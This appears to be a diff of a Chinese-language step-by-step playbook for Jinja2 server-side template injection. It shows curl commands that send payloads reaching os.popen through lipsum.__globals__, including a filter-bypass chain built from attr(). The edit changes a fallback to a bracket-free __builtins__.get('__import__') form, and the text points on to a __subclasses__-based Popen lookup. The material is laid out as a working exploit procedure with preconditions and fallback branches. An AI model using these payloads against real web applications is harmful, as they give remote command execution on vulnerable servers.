@@ -179,7 +179,7 @@ curl -s -G --data-urlencode "name={{lipsum.__globals__['os'].popen('id').read()}
 curl -s -G --data-urlencode "name={{lipsum|attr('__globals__')|attr('__getitem__')('os')|attr('popen')('id')|attr('read')()}}" "http://t/"
 ```
 **前提**：`__globals__` 可达。
-**失败分支**：`os` 不在 globals → 换 `__builtins__['__import__']('os').popen(...)`；再不行走 Step 5。
+**失败分支**：`os` 不在 globals → 换 `__builtins__.get('__import__')('os').popen(...)`；再不行走 Step 5。
 
 ### Step 5
 **目的**：`__subclasses__` 兜底定位 Popen。
